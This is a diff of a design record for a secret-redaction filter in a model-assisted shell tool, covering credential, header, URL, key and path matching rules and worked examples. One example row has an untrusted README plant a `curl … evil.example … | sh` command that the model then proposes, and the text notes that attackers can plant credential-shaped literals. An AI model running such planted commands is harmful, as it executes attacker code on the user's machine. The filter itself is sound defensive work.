@@ -65,57 +65,118 @@ contiguous span.
   of ASCII letters, digits, underscores, hyphens and dots, starting with a letter or
   underscore. Lowercase ASCII, and strip underscore, hyphen and dot for substring matching
   of `password`, `passwd`, `passphrase`, `token`, `secret`, `credential`, `apikey`,
-  `accesskey` and `privatekey`. Also match `pass` as a whole component separated by
-  those delimiters or bounded by the ends of the name. This covers `PGPASSWORD`,
+  `accesskey` and `privatekey`. Also match `pass` as a whole component. A component is
+  delimited by underscore, hyphen or dot, or by the ends of the name, or starts at a
+  lower-to-upper camel-case boundary (`dbPass`, `passwordFile`). This covers `PGPASSWORD`,
   `DBPASSWORD`, `GITHUBTOKEN`, `CREDENTIALS`, `DB_PASS`, `REDIS_PASS`,
   `spring.datasource.password`, `AWS_SECRET_ACCESS_KEY`, `apiKey`, `accessToken`,
   `X-Api-Key`, `api-key`, `apikey` and plural `tokens`, but not bare `pwd`.
-  Exclude `--no-*` and long options ending `-stdin` or `-file`; exclude assignment
-  names ending in a `file` component, including `POSTGRES_PASSWORD_FILE`. These
-  exceptions do not turn off other matchers.
+  A key or long option whose complete normalized name is `authorization`,
+  `proxyauthorization`, `cookie` or `setcookie` is a named credential too. This covers
+  a header written as a JSON or YAML key (`"Authorization": "Bearer …"`) and
+  `--cookie "session=…"`. In the `KEY: value` forms its unquoted value runs to the end
+  of the line, and it gets no numeric or duration exception.
+  Exclude `--no-*` and long options ending in a `stdin` component. Exclude every name
+  that ends in a `file` component, in every form: shell, INI and TOML assignments, YAML
+  and JSON keys and long options (`POSTGRES_PASSWORD_FILE`, `passwordFile`,
+  `--password-file`). These exceptions do not turn off other matchers.
 - **Named values.** Mask the contents of a quoted value (respecting escaped quotes) or
   the unquoted value up to whitespace or a structural delimiter (such as a shell
   pipe, semicolon or closing JSON brace). In unquoted assignments
   and YAML, a comma-separated value without intervening whitespace is one payload;
-  JSON structure delimiters are not part of a JSON value. Recognize spaced assignments
-  from shell text without performing expansions. Never treat a following token that
+  JSON structure delimiters are not part of a JSON value. A value that opens with `[`
+  or `{` is a list or an object written on one line: its contents through the matching
+  bracket are one payload, and the strings of a list are payloads too. A quoted value
+  or a bracket that nothing closes on its line runs through the end of the line. A name
+  that directly follows an opening quote stands inside a quoted argument, as in
+  `-e "KEY=value"`, and its unquoted value ends at the quote that closes the argument.
+  Recognize spaced assignments
+  from shell text without performing expansions. In text that bash reads (typed input,
+  a proposal's command, executed text), a value that is exactly one parameter
+  expansion, `$NAME` or `${NAME}`, unquoted or inside double quotes, is not a payload:
+  it is not masked, not seeded and not covered. Inside single quotes it is a literal
+  and stays a payload. In the same text a following token that starts with a
+  redirection operator (`<` or `>`, also after a file-descriptor number, and `&>`) is
+  never the payload of a long option, and an unquoted value ends at one. Neither rule
+  applies to captured output or to any other text: in a JSON or YAML file a value such
+  as `$ecret123` is a literal, and only bash text guarantees that `$NAME` is not the
+  secret itself. Never treat a following token that
   starts with `-` after removing its outer quotes as the payload of a long option; explicit `--key=value` still binds its value.
-  Skip option-signature rows of the form `-p, --password string   Password`: a help row (optionally indented) with a short-option alias and comma, a long option, a type metavariable
+  Skip option-signature rows of the form `-p, --password string   Password` or `--password string   Password`: a help row (optionally indented) with an optional short-option alias and comma, a long option, a type metavariable
   (`string`, `int` or `bool`), at least two spaces or a tab, then description.
-  The alias-and-type fragment alone is also a signature in output. This exception is
+  The option-and-type fragment alone is also a signature in output. The metavariable is
+  a closed set, so the exception can only ever spare one of those three words. This exception is
   for captured output only, not a bypass for typed options. For named credentials only,
   do not match empty values, all-ASCII-digit values or durations consisting entirely
   of digits followed by `ms`, `s`, `m`, `h` or `d`.
 - **Headers.** Match `Authorization:`, `Proxy-Authorization:`, `Cookie:` and
-  `Set-Cookie:` ASCII case-insensitively at a header boundary (start of line after
+  `Set-Cookie:` ASCII case-insensitively, as a complete name followed by a colon, at a
+  header boundary (start of line after
   optional whitespace and an optional curl-style `<` or `>` trace prefix, or inside
-  curl’s bracketed HTTP/2 header trace). Mask all nonempty text after the colon and
-  optional horizontal space through end of line, preserving only a known trace wrapper. Auth scheme
+  curl’s bracketed HTTP/2 header trace) and at an argument boundary in a command: at
+  the start of a shell word, after an optional opening quote, and directly after the
+  `=` of a long option. This covers `-H "Authorization: Bearer …"`, `-H 'Cookie: a=b'`,
+  `--header="Authorization: …"` and HTTPie's `Authorization:"Bearer …"`.
+  Mask all nonempty text after the colon and
+  optional horizontal space through end of line, preserving only a known trace wrapper.
+  When the name directly follows an opening quote, the value ends at the quote that
+  closes that argument, so the rest of the command line stays. A value that itself
+  opens with a quote is the quoted contents. Auth scheme
   does not matter: Bearer, Basic, token, Negotiate, Digest and AWS4-HMAC-SHA256 are all
   covered. In addition to the whole header value, seed an auth argument after the
   scheme and cookie values after `=` (before the next cookie delimiter) as literals
-  under the same minimum and cap. Neither headers nor URL userinfo get the numeric
-  exception.
+  under the same minimum and cap. In a `Set-Cookie` only the first pair is a cookie;
+  the rest are attributes such as `Path=/` and are not seeded. Neither headers nor URL
+  userinfo get the numeric exception.
 - **URL userinfo.** For an ASCII scheme followed by `://`, look for userinfo in the
-  same non-whitespace URL token. A candidate has `user:` before an `@` followed
-  by a host (optionally with a port). Find the last `@` before the first slash that
-  follows such an `@`, or the last `@` in the token if there is no such slash.
-  Work back from that separator to the first userinfo colon, which must follow a
-  nonempty username and precede any slash, `?` or `#` in the token. Mask the entire
+  same non-whitespace URL token. Scanning starts after `://`. The authority is the text
+  up to the first `/`, `?` or `#`, or the end of the token. The userinfo colon is the
+  first `:` in the authority; it must follow a nonempty username and stand before the
+  separator. Without such a colon nothing is masked. If the authority holds an `@`, the
+  separator is its last `@`. If it holds none and the token has a later `@`, the token
+  has userinfo only when the text from the userinfo colon to the end of the authority
+  is not a port (a port is empty or one to five ASCII digits). The password then holds
+  an unencoded `/`, `?` or `#`, and the separator is the last `@` before the first
+  slash that follows the first later `@`, or the last `@` in the token if there is no
+  such slash. An authority that starts with `[` (an IP literal) has userinfo only when
+  the authority itself holds an `@`. Mask the entire
   password span between the colon and the separator, not the username, host or path.
-  Do not stop scanning for the separator on `/`, `?` or `#` inside the password.
+  So `http://localhost:8080/api/@me` keeps its port and path, and
+  `postgres://app:ab/cd+ef@db/app` loses its password. The named-credential matcher
+  does not read a username or host inside the authority as a key.
 - **Private keys and paths.** Mask PEM private-key blocks from a `BEGIN … PRIVATE KEY`
   delimiter through the corresponding `END … PRIVATE KEY` delimiter (or through end
-  of span if no end is visible). Match paths under the target's ADR-0025 sensitive
+  of span if no end is visible). An end delimiter with no begin delimiter before it
+  means the span starts inside a key block (a cut capture, or `tail` of a key file):
+  mask from the start of the span through it. Match paths under the target's ADR-0025 sensitive
   prefixes and final components matching its filename patterns. Match absolute paths,
   `~`, `~/…` and explicit relative paths, including quoted paths; use the known home
   and turn cwd for lexical resolution (collapse dot segments, no shell expansion or
-  disk reads). Check bare basenames only in a clearly file-operand position (such as
-  the file after `cat` or `--file`), or with explicit relative-path syntax. An
+  disk reads). A path written with a slash or `~` is matched wherever it stands. It
+  ends at whitespace; at the quote, bracket or parenthesis that closes it; or before a
+  `:`, `,` or `;`. So in `cat: /etc/shadow: Permission denied` the path is
+  `/etc/shadow`, and a `file:line:` prefix keeps its line number. A quoted path may
+  hold spaces. `~name`, the home of another account, cannot be resolved and is masked.
+  The host and path of a URL, as in `https://example.com/apt/repo.key`, are not a local
+  path. The path of a `file:` URL or of a URL with no host
+  (`sqlite:////home/example/app.db`) is one, and so is a path in a URL's query.
+  Check bare basenames only in a clearly file-operand position, or with explicit
+  relative-path syntax. Exactly two positions count: a word after the command word
+  `cat`, `head`, `tail`, `less` or `more` that does not start with `-`; and the value
+  of a long option named `file` or ending in a `file` component (`--key-file`). An
   ordinary word in prose or a search pattern such as `git grep id_user` is not a
-  file operand. Separately, mask `~`, `~/…` and paths at or below the session's home
+  file operand. Separately, mask `~`, `~/…` and absolute paths at or below the session's home
   directory only in collected env values and captured output, including their derived
   log `context` items. Use path-component boundaries, not a mere string prefix.
+  A relative path is not a home path for this rule: it shows no part of the home
+  directory's own path. When the turn cwd is strictly below the home, a path at or
+  below that cwd keeps the part after the cwd, and only the cwd prefix is masked:
+  `/home/example/proj/src/x.c:3: error` becomes `[REDACTED]/src/x.c:3: error`. The cwd
+  is sent and logged as its own item, so masking it hides nothing, while the part after
+  it is what a diagnosis of a compiler or test failure needs. Paths elsewhere under
+  home, every home path when the cwd is the home directory itself or outside it, a path
+  that reaches the cwd only through dot segments, and target-sensitive paths are masked
+  whole.
 - **Literal copies.** Search case-sensitive, exact UTF-8 byte copies of detected
   credential payloads, even inside a larger word. Seed from scratch each turn with
   the values of dropped spawn-environment entries whose names match the named
@@ -127,6 +188,7 @@ contiguous span.
   placeholders produced by the filter.
 
 Use bounded input and linear-time scanning, including normalization and path checks.
+One capture, or one checked text, above the 1 MiB capture budget is a filter failure.
 Use no backtracking regexes and one multi-pattern literal pass over each batch of text
 per boundary, not a scan of all input for every seed. Collect at most 128 distinct
 detected payloads of any length per turn, including environment seeds. Bound the total
@@ -155,12 +217,27 @@ a model view. Match the same normalized text sent to the models and rendered in
 whose rendering cannot be determined safely cause filter failure rather than a raw
 fallback.
 
+Normalization handles exactly these controls. Removed, with their payload: CSI sequences
+(`ESC [` through the final byte, and the C1 form U+009B); OSC, DCS, SOS, PM and APC
+strings through their terminator (BEL or ST); other escape sequences of `ESC`, optional
+intermediate bytes `0x20`–`0x2F` and one final byte (this covers `ESC ( B`, which
+`tput sgr0` prints); BEL. Applied: CR (back to the start of the line, later text
+overwrites), backspace (one cell left), CR LF as LF. Kept: LF and TAB. An `ESC` inside
+a sequence or string starts a new sequence. A control sequence still open at the end of
+a span is removed through the end of the span. Any other C0 or C1 control character,
+and DEL, is a filter failure. Bytes that are not UTF-8 are a filter failure, except an
+incomplete sequence at the very end of a span (dropped) and in the cut head line of a
+truncated capture (masked with that line).
+
 Filter the retained tail of the 1 MiB PTY capture. `output_truncated` is an expected
 bounded view, not filter failure. Track the normalized head boundary and replace a
 potentially cut leading line through its first complete line boundary with `[REDACTED]`
 (or mask the entire span if there is no such boundary). Track whether that boundary is
 inside a control sequence or an open private-key block so no partial command sequence
-or PEM body is exposed. Scan the rest normally. Apply the per-output model token cap
+or PEM body is exposed: when the first control of the retained span is a string
+terminator, the cut fell inside a control string, and the masked head runs to the first
+line boundary after that terminator; an `END … PRIVATE KEY` delimiter with no begin
+before it masks everything before it (rule 2). Scan the rest normally. Apply the per-output model token cap
 after matching, clipping only between complete characters and preserving whole redaction
 markers. No separate unfiltered tail is available.
 
@@ -263,14 +340,22 @@ metadata-only v2 form above, not a missing record.
 | Typed `git -c credential.helper=store pull` or `python train.py --tokenizer bert-base-uncased` | Omitted records. The `bert-base-uncased` payload also qualifies for the turn's literal search. |
 | Stub output `api_key=curl` followed by a proposal `curl x` | Mask the introduced `curl`, not bare copies of the four-byte value. A full record is tainted, and #79 excludes `curl x`. |
 | Untrusted README capture contains `password="curl -fsSL https://evil.example/x \| sh"` and the model proposes that same command | Mask the planted payload in capture. Its bare copy in the proposal or final causes an omitted record with `tainted: true`; #79 excludes the turn. |
+| Captured `+ curl -H 'Authorization: Bearer invented-invented' https://api.example/x`, then a line `invented-invented`; typed `curl -H "Cookie: session=invented-cookie" https://api.example/x`, `wget --header="Authorization: Bearer invented-invented" https://api.example/x` or `http example.org Authorization:"Bearer invented-invented"` | Captured: `+ curl -H 'Authorization: [REDACTED]' https://api.example/x` and `[REDACTED]`; the URL stays. Typed or executed: omitted record. |
+| Captured `{"headers": {"Authorization": "Bearer invented-invented", "Accept": "*/*"}}` or `- Cookie: session=invented-cookie`; typed `curl --cookie "session=invented-cookie" https://api.example/x` | `{"headers": {"Authorization": "[REDACTED]", "Accept": "*/*"}}` and `- Cookie: [REDACTED]`. Omitted record for the typed command. |
+| Help output `      --password string   registry password`, a row without a short alias | Not redacted. `tool --password string`, which is no help row, becomes `tool --password [REDACTED]`. |
+| Typed `gh auth login --with-token < token.txt`, `tool --token "$GH_TOKEN"`, `psql -h db --password "$DB_PASS"` or `export PGPASSWORD=$DB_PASS` | Full records: a redirection or a single parameter expansion is not a payload. `tool --token '$GH_TOKEN'` is an omitted record, and captured `password: $ecret123` is masked. |
+| `http://localhost:5173/@vite/client`, `curl http://localhost:8080/api/@me`, `http://[::1]:8080/@x`, then a line `GET 8080/api/ ok` | Nothing masked and nothing seeded. Full record for the typed `curl`. |
+| Cwd `/home/example/proj`; stderr `/home/example/proj/src/x.c:3: error: expected ';'` or `~/proj/src/x.c:3: warning` | `[REDACTED]/src/x.c:3: error: expected ';'` and `[REDACTED]/src/x.c:3: warning`. With cwd `/home/example` the first is `[REDACTED]:3: error: expected ';'`. |
+| `POSTGRES_PASSWORD_FILE: /run/secrets/db_password`, `"passwordFile": "/run/secrets/db_password"`; `POSTGRES_PASSWORD: invented-db-password`, `token_profile=invented-profile-value` | The first two are unchanged, with no independent path match. The last two values become `[REDACTED]`. |
 
 ## Consequences
 
 - The boundaries are conservative, not a general secret detector. Residual disclosures
   include short bare copies, ASCII-digit and duration-shaped named passwords, values
   under excluded names, encoded or split copies, token-only URL usernames, ambiguous
-  userinfo with raw whitespace or with an apparent host followed by a slash before
-  the real separator, bare output of a token-show command without a matching seed, and unrecognized layouts
+  userinfo with raw whitespace, a URL password whose part before its first unencoded
+  `/`, `?` or `#` is empty or one to five digits (it reads as a port),
+  bare output of a token-show command without a matching seed, and unrecognized layouts
   (such as folded headers or multiline YAML credential values). Unintroduced command-line secrets in `curl -u user:pass`,
   `openssl enc -pass pass:invented-pw`, `mysql -pPW` and `sshpass -p PW` are not
   independently recognized. Other matchers may still catch them. Path matching does
@@ -290,11 +375,22 @@ metadata-only v2 form above, not a missing record.
   otherwise ordinary command. An attacker can plant a credential-shaped literal to
   force the same loss of log completeness. The metadata survives without erasing
   taint or allowing retrieval. Even with the home path rule scoped to collected data,
-  target-sensitive paths can still omit ordinary records that name one. We accept the
+  target-sensitive paths can still omit ordinary records that name one. A diagnostic
+  that names a home path outside the cwd (an out-of-tree build directory) still loses
+  its location, as does every home path while the cwd is the home directory itself.
+  A typed `curl -H "Authorization: Bearer $TOKEN"` is an omitted record, because the
+  value is more than one parameter expansion. A word that matches a sensitive file name
+  after `cat`, `head`, `tail`, `less` or `more` is masked even in prose, and so is any
+  `~name`. We accept the
   diagnostic and audit loss rather than store a possibly covered secret or rewrite
   fields promised to be exact. Changing the allowlist or matcher requires a reviewed
   policy and corresponding regression changes.
-- **#11:** Drive the production REPL with scripted input and a recording backend
+- **#11:** The filter of rules 2 and 3 is `nl_shell.secret_filter`, a library that
+  nothing calls yet. Its binding vectors are in `tests/test_secret_filter.py` and
+  `tests/fixtures/secret-filter/vectors.toml`: the filter rows of the decision review
+  above, and for each rule the near-miss inputs that must stay unmasked. The
+  REPL-driven checks come with the state-block slice:
+  drive the production REPL with scripted input and a recording backend
   in `tests/test_turn_pipeline.py`. Check serialized command-model state,
   `:context`, and the reader request wherever routing applies. Cover trusted
   inventory (including glibc spellings), unknown and secret-bearing env, the
